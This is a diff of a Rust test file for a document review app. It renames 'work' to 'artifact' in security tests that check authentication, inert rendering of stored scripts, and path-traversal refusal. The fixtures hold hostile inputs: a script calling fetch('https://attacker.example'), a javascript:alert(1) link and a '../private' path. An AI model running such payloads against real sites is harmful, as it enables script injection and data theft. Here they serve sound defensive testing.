@@ -9,7 +9,7 @@ use factkeep_contract::{Body, Bytes, File, Review, Store};
 use factkeep_review::{Options, SealError, StartError, start};
 use factkeep_store_memory::MemoryStore;
 use serde_json::{Value, json};
-use support::{Desk, clock, desk, key, latest, number, open, put, report, work};
+use support::{Desk, artifact, clock, desk, key, latest, number, open, put, report};
 
 fn host(desk: &Desk) -> String {
     format!("127.0.0.1:{}", desk.port)
@@ -61,10 +61,13 @@ fn data_needs_the_secret() {
     let desk = desk();
     let host = host(&desk);
     let wrong = format!("Bearer {}", "0".repeat(64));
-    let in_address = format!("GET /api/work?key=reports/july&secret={}", desk.secret);
-    for path in
-        ["GET /api/home", "GET /api/work?key=reports/july", "GET /api/content?key=reports/july", &in_address]
-    {
+    let in_address = format!("GET /api/artifact?key=reports/july&secret={}", desk.secret);
+    for path in [
+        "GET /api/home",
+        "GET /api/artifact?key=reports/july",
+        "GET /api/content?key=reports/july",
+        &in_address,
+    ] {
         for headers in
             [vec![("Host", host.as_str())], vec![("Host", host.as_str()), ("Authorization", &wrong)]]
         {
@@ -141,14 +144,14 @@ fn stored_scripts_stay_data() {
     let body = Body::Markdown(format!(
         "{SCRIPT}\n\n[x](javascript:alert(1))\n\n| {SCRIPT} |\n| - |\n| {SCRIPT} |\n"
     ));
-    put(&store, "bad/report", work(SCRIPT, body, vec![], &[("bad/value", 1)]));
+    put(&store, "bad/report", artifact(SCRIPT, body, vec![], &[("bad/value", 1)]));
     let desk = open(store);
     let comment = json!({"key": "bad/report", "version": 1, "words": SCRIPT});
     assert_eq!(desk.post("/api/comment", comment).status, 200);
-    let mut answers: Vec<_> = ["/api/home", "/api/work?key=bad/report", "/api/work?key=bad/value"]
+    let mut answers: Vec<_> = ["/api/home", "/api/artifact?key=bad/report", "/api/artifact?key=bad/value"]
         .map(|path| desk.get(path))
         .into();
-    answers.push(desk.get(&format!("/api/work?key={}", SCRIPT.replace(' ', "%20").replace('"', "%22"))));
+    answers.push(desk.get(&format!("/api/artifact?key={}", SCRIPT.replace(' ', "%20").replace('"', "%22"))));
     for answer in &answers {
         assert_eq!(answer.header("Content-Type"), "application/json");
         assert_eq!(answer.header("X-Content-Type-Options"), "nosniff");
@@ -181,8 +184,8 @@ fn stored_scripts_stay_data() {
 fn a_page_is_sent_without_any_rights() {
     let html = "<p id=\"total\">41,200</p><script>fetch('https://attacker.example')</script>";
     let store = MemoryStore::new(clock());
-    put(&store, "pages/a", work("A", Body::Html(html.into()), vec![], &[]));
-    put(&store, "pages/a", work("A", Body::Html("two".into()), vec![], &[]));
+    put(&store, "pages/a", artifact("A", Body::Html(html.into()), vec![], &[]));
+    put(&store, "pages/a", artifact("A", Body::Html("two".into()), vec![], &[]));
     let desk = open(store);
     let ticket = desk.post("/api/frame", json!({"key": "pages/a", "version": 1})).json();
     let path = ticket["frame"].as_str().unwrap().to_owned();
@@ -202,7 +205,7 @@ fn a_page_is_sent_without_any_rights() {
     assert_eq!(desk.raw(&format!("GET {path}"), &elsewhere, "").status, 403);
     assert_eq!(desk.get("/frame/0000000000000000").status, 404);
     // The page's words reach the app only as data, never as something it could run.
-    assert_eq!(desk.get("/api/work?key=pages/a").header("Content-Type"), "application/json");
+    assert_eq!(desk.get("/api/artifact?key=pages/a").header("Content-Type"), "application/json");
 }
 
 #[test]
@@ -210,7 +213,7 @@ fn an_svg_is_a_page_and_only_known_images_are_images() {
     let store = MemoryStore::new(clock());
     let file = |media: &str| {
         let bytes = Bytes::Base64("PHN2Zy8+".into());
-        work("F", Body::File(File { name: "a".into(), media: media.into(), bytes }), vec![], &[])
+        artifact("F", Body::File(File { name: "a".into(), media: media.into(), bytes }), vec![], &[])
     };
     put(&store, "files/svg", file("image/svg+xml"));
     put(&store, "files/png", file("image/png"));
@@ -253,7 +256,7 @@ fn no_path_leaves_the_app() {
         assert!([400, 404].contains(&answer.status), "{path} gave {}", answer.status);
         assert!(!answer.text().contains("private words"), "{path}");
     }
-    let hash = json!({"_work": {"title": "A", "body": {"file": {"name": "a", "media": "image/png",
+    let hash = json!({"_artifact": {"title": "A", "body": {"file": {"name": "a", "media": "image/png",
         "bytes": {"outside": {"sha256": "../private", "size": 13}}}}}});
     put(&*desk.store, "files/bad", number(hash, "x"));
     let answer = desk.get("/api/content?key=files/bad&version=1");
@@ -268,7 +271,7 @@ fn a_large_file_must_match_its_hash() {
     let sha256 = "2cf24dba5fb0a30e26e83b2ac5b9e29e1b161e5c1fa7425e73043362938b9824"; // of "hello"
     let bytes = Bytes::Outside { sha256: sha256.into(), size: 5 };
     let file = File { name: "a.png".into(), media: "image/png".into(), bytes };
-    put(&*desk.store, "files/large", work("Large", Body::File(file), vec![], &[]));
+    put(&*desk.store, "files/large", artifact("Large", Body::File(file), vec![], &[]));
     let path = "/api/content?key=files/large&version=1";
     let missing = desk.get(path);
     assert_eq!(missing.status, 404);
@@ -350,14 +353,16 @@ fn odd_requests_get_a_clear_answer_and_the_app_goes_on() {
     }
     let huge = desk.post("/api/comment", json!({"words": "a".repeat(200_000)}));
     assert_eq!(huge.status, 413);
-    for path in ["/api/work", "/api/work?key=none", "/api/work?key=reports/july&version=x", "/w/%ff"] {
+    for path in
+        ["/api/artifact", "/api/artifact?key=none", "/api/artifact?key=reports/july&version=x", "/w/%ff"]
+    {
         assert!([400, 404].contains(&desk.get(path).status), "{path}");
     }
     let mut broken = TcpStream::connect(("127.0.0.1", desk.port)).unwrap();
     broken.write_all(b"\0\0 nonsense\r\n\r\n").unwrap();
-    put(&*desk.store, "work/odd", number(json!({"_work": {}}), "x"));
+    put(&*desk.store, "artifact/odd", number(json!({"_artifact": {}}), "x"));
     assert_eq!(desk.get("/api/home").status, 200);
-    assert!(desk.see("work/odd")["unreadable"].as_str().unwrap().contains("title"));
+    assert!(desk.see("artifact/odd")["unreadable"].as_str().unwrap().contains("title"));
     assert!(
         support::block(desk.store.history(&[Review::scope(&key("reports/july"))], Default::default()))
             .is_ok()
@@ -369,11 +374,11 @@ fn odd_requests_get_a_clear_answer_and_the_app_goes_on() {
 fn a_long_table_is_whole() {
     let rows: Vec<Vec<Value>> = (0..20_000).map(|n| vec![json!(format!("row {n}")), json!(n)]).collect();
     let table =
-        json!({"_work": {"title": "Long", "body": {"table": {"columns": ["Name", "N"], "rows": rows}}}});
+        json!({"_artifact": {"title": "Long", "body": {"table": {"columns": ["Name", "N"], "rows": rows}}}});
     let store = MemoryStore::new(clock());
     put(&store, "long", number(table.clone(), "x"));
     let mut changed = table;
-    changed["_work"]["body"]["table"]["rows"][19_999][1] = json!(-1);
+    changed["_artifact"]["body"]["table"]["rows"][19_999][1] = json!(-1);
     put(&store, "long", number(changed, "x"));
     let desk = open(store);
     let seen = desk.see("long");
@@ -384,15 +389,15 @@ fn a_long_table_is_whole() {
     assert_eq!(answer.status, 200);
 }
 
-/// Scenario: review-app: A work is too large to show
+/// Scenario: review-app: An artifact is too large to show
 #[test]
-fn a_huge_work_is_offered_as_a_download() {
+fn a_huge_artifact_is_offered_as_a_download() {
     let text = "word ".repeat(1_800_000);
     let store = MemoryStore::new(clock());
-    put(&store, "huge", work("Huge", Body::Markdown(text.clone()), vec![], &[]));
+    put(&store, "huge", artifact("Huge", Body::Markdown(text.clone()), vec![], &[]));
     put(&store, "report", report("1", "Small.", 1));
     let desk = open(store);
-    let seen = desk.get("/api/work?key=huge");
+    let seen = desk.get("/api/artifact?key=huge");
     assert!(seen.body.len() < 10_000);
     assert!(seen.json()["too_large"].as_u64().unwrap() > 9_000_000);
     assert_eq!(desk.get("/api/content?key=huge&version=1").body.len(), text.len());
